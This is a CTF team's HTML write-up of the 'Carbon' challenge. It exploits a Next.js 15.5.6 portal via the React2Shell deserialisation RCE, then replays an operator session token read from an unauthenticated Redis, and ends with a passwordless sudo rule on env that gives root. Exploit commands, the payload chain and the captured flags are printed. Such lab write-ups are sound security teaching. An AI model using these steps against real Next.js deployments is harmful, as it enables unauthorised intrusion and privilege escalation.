@@ -1,0 +1,234 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Carbon · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A Next.js 15.5.6 portal falls to React2Shell RCE; an unauthenticated Redis holds the operator session token, and a leftover passwordless sudo on env gives root." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>carbon</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Carbon <span class="page-sub">React2Shell to a Redis session replay</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-pwn">pwn</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{c4rb0n_c4ch3d_s3ss10n_r3pl4y::oxVLsVhhGUOQ}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{c4rb0n_c4ch3d_s3ss10n_r3pl4y::oxVLsVhhGUOQ}</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>&quot;Platypus Freight&quot; ships a Next.js <strong>15.5.6</strong> customer portal (React 19.2.0, App Router) with a
+single server action, <code>queueEmissionsReport</code>. Version &lt; 15.5.7 is vulnerable to <strong>React2Shell</strong>
+(CVE-2025-66478 / CVE-2025-55182): a prototype-pollution / path-traversal bug in the React
+Flight <em>reply</em> deserialiser lets an unauthenticated attacker reach <code>Function()</code> and execute
+code, <strong>before</strong> the action ID is even validated. The foothold process is <code>nextjs</code>. From there,
+a world-readable <code>/entrypoint.sh</code> discloses the scheme: the operator&#39;s OS password equals
+<code>sha256(&quot;carbon-operator:&quot;+FLAG_USER)[:24]</code>, that password is only handed out by an internal admin
+API to a caller holding the operator session, and the ops dashboard keeps that session token in
+an <strong>unauthenticated Redis</strong> at <code>127.0.0.1:6379</code>. Read the token, ask the admin API for the
+credential, <code>su operator</code> for the user flag, then walk a leftover passwordless <code>sudo</code> rule on
+<code>/usr/bin/env</code> to root.</p>
+<p>The two decoys that cost time: the report form&#39;s three input fields (all sanitised — see below)
+and <code>.env.local</code> (dead/rotated DB URL with masked creds).</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="step-1-foothold-react2shell-cve-2025-66478-cve-2025-55182"><a class="wu-anchor" href="#step-1-foothold-react2shell-cve-2025-66478-cve-2025-55182" aria-hidden="true">#</a>Step 1 — Foothold: React2Shell (CVE-2025-66478 / CVE-2025-55182)</h3>
+<p>The portal is Next.js <strong>15.5.6</strong> (<code>package.json</code>) with a server action
+<code>queueEmissionsReport</code> (id <code>60f4f9bc7abe671ede01b0b6a7e45bdb2985d7ec33</code>, leaked in
+<code>page.js</code>). We used the public toolkit <code>freeqaz/react2shell</code>
+(&lt;<a href="https://github.com/freeqaz/react2shell">https://github.com/freeqaz/react2shell</a>&gt;).</p>
+<p>Detection (non-destructive — POST any route with a <code>Next-Action: x</code> header and a crafted
+multipart body; a vulnerable build answers HTTP 500 with a <code>E{&quot;digest&quot;:...}</code> body):</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">./react2shell/detect.sh http://&lt;target&gt;/portal</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># -&gt; VULNERABLE</span></span></span></code></pre>
+      
+    </figure><p>Command execution, stdout exfiltrated via the <code>x-action-redirect</code> header (HTTP 303):</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">./react2shell/exploit-redirect.sh http://&lt;target&gt;/portal <span class="hljs-string">&quot;id&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># -&gt; uid=1001(nextjs) gid=1001(nextjs) groups=1001(nextjs)</span></span></span></code></pre>
+      
+    </figure><p>Our robust runner wraps the payload and JSON-escapes the command, because <strong>an unescaped double
+quote inside <code>CMD</code> breaks the Flight payload</strong> (the trap that made the first attempts return
+<code>[rce failed]</code>):</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment"># rce.sh &lt;url&gt; &#x27;&lt;cmd&gt;&#x27;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">./rce.sh http://&lt;target&gt;/portal <span class="hljs-string">&#x27;cat /entrypoint.sh&#x27;</span></span></span></code></pre>
+      
+    </figure><p>The core payload (part 0 of the multipart body) is the standard prototype-chain hop
+<code>$1:__proto__:then</code> → <code>Chunk.prototype.then</code> → fake <code>resolved_model</code> chunk whose
+<code>_response._formData.get</code> is the <code>Function</code> constructor and <code>_response._prefix</code> is the attacker
+JS — see <code>react2shell/PAYLOAD_REFERENCE.md</code> and <code>react2shell/EXPLOIT_NOTES.md</code> for the full
+line-by-line trace of <code>ReactFlightReplyServer.js</code>.</p>
+<blockquote>
+<p><strong>Dead end:</strong> the visible &quot;Request an emissions report&quot; form (fields <code>account</code>, <code>quarter</code>,
+<code>kind</code>) is <em>not</em> the bug. All three are sanitised by <strong>split-on-<code>;</code></strong>, so <code>PF-123456;id</code> only
+queues a report for <code>PF-123456</code>. <code>post.sh</code> demonstrates this — no command injection there. The
+RSC deserialisation bug is the real door.</p>
+</blockquote>
+<h3 id="step-2-nextjs-operator-cached-session-replay"><a class="wu-anchor" href="#step-2-nextjs-operator-cached-session-replay" aria-hidden="true">#</a>Step 2 — nextjs → operator (cached-session replay)</h3>
+<p><code>/entrypoint.sh</code> is world-readable and leaks the whole design:</p>
+<ul>
+<li>The operator OS password is <code>sha256(&quot;carbon-operator:&quot; + FLAG_USER)[:24]</code>.</li>
+<li><code>/opt/carbon/ops-notes.md</code> (0644) adds that the operator password is only handed out by the
+internal admin API to a caller presenting the <strong>operator session</strong>.</li>
+<li>The ops dashboard keeps that session token in <strong>Redis</strong> at <code>127.0.0.1:6379</code> with <strong>no auth</strong>,
+key <code>session:operator</code> (short TTL; the dashboard refreshes it, so read it live).</li>
+</ul>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">T=$(redis-cli -h 127.0.0.1 -p 6379 GET session:operator)   <span class="hljs-comment"># e.g. DIpRyjE4PI-CD57HkiXT-CFCPVeIx8CX</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">curl -s -H <span class="hljs-string">&quot;Authorization: Bearer <span class="hljs-variable">$T</span>&quot;</span> http://127.0.0.1:9000/admin/operator-credential</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-comment"># -&gt; 433c41611683e1a345c3276b</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-built_in">printf</span> <span class="hljs-string">&#x27;433c41611683e1a345c3276b\n&#x27;</span> | su operator -c <span class="hljs-string">&#x27;cat /home/operator/user.txt&#x27;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-comment"># -&gt; PP{c4rb0n_c4ch3d_s3ss10n_r3pl4y::oxVLsVhhGUOQ}</span></span></span></code></pre>
+      
+    </figure><h3 id="step-3-operator-root-leftover-gtfobins-sudo-rule"><a class="wu-anchor" href="#step-3-operator-root-leftover-gtfobins-sudo-rule" aria-hidden="true">#</a>Step 3 — operator → root (leftover GTFOBins sudo rule)</h3>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-built_in">sudo</span> -l</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># (root) NOPASSWD: /usr/bin/env</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-built_in">sudo</span> -n /usr/bin/env bash -c <span class="hljs-string">&#x27;cat /root/root.txt&#x27;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"><span class="hljs-comment"># -&gt; PP{0p3r4t0r_3nv_1s_r00t::oh5K0X2KtiAP}</span></span></span></code></pre>
+      
+    </figure><p><code>ops-notes.md</code> even flags it as a TODO — <em>&quot;drop the temporary sudo rule for operator once the env
+check script exists&quot;</em> — the leftover rule is the bug.</p>
+<h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">PP{c4rb0n_c4ch3d_s3ss10n_r3pl4y::oxVLsVhhGUOQ}   # user  — /home/operator/user.txt
+PP{0p3r4t0r_3nv_1s_r00t::oh5K0X2KtiAP}            # root  — /root/root.txt</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong>JSON-escape the command.</strong> Double quotes inside the RCE command must be JSON-escaped or the
+Flight multipart payload breaks and you get no output. <code>rce.sh</code> uses Python <code>json.dumps()</code> to
+build <code>_prefix</code>, which is why it is reliable and <code>exploit-*.sh</code> one-liners are fragile.</li>
+<li><strong>The report form is a decoy</strong> (split-on-<code>;</code> sanitisation on every field). Don&#39;t burn time on
+injection there.</li>
+<li><strong><code>.env.local</code> is a decoy</strong> — DB URL is dead/rotated, credentials masked.</li>
+<li>Redirect mode (HTTP 303, output in <code>x-action-redirect</code>) works in <em>production</em>; throw mode
+(HTTP 500, output in the error body) is sanitised to <code>{digest}</code> in production. Use redirect.</li>
+<li>The Redis token has a short TTL. If <code>GET session:operator</code> returns nil, re-trigger the
+dashboard (the dashboard refreshes it) and read again immediately.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#step-1-foothold-react2shell-cve-2025-66478-cve-2025-55182">Step 1 — Foothold: React2Shell (CVE-2025-66478 / CVE-2025-55182)</a></li><li><a href="#step-2-nextjs-operator-cached-session-replay">Step 2 — nextjs → operator (cached-session replay)</a></li><li><a href="#step-3-operator-root-leftover-gtfobins-sudo-rule">Step 3 — operator → root (leftover GTFOBins sudo rule)</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="bish-bash-bosh.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Bish Bash Bosh</span></a>
+    <a class="wu-pager-link wu-pager-next" href="card-counting.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Card Counting</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
